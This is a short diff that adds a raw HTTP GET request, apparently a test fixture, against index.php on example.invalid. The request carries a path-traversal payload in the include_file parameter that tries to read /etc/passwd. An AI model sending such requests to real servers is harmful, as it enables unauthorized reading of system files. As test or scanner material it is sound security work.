@@ -1,0 +1,4 @@
+GET /index.php?gz=1&include_file=../../../../etc/passwd HTTP/1.1
+Host: example.invalid
+Accept-Encoding: gzip, deflate, br
+
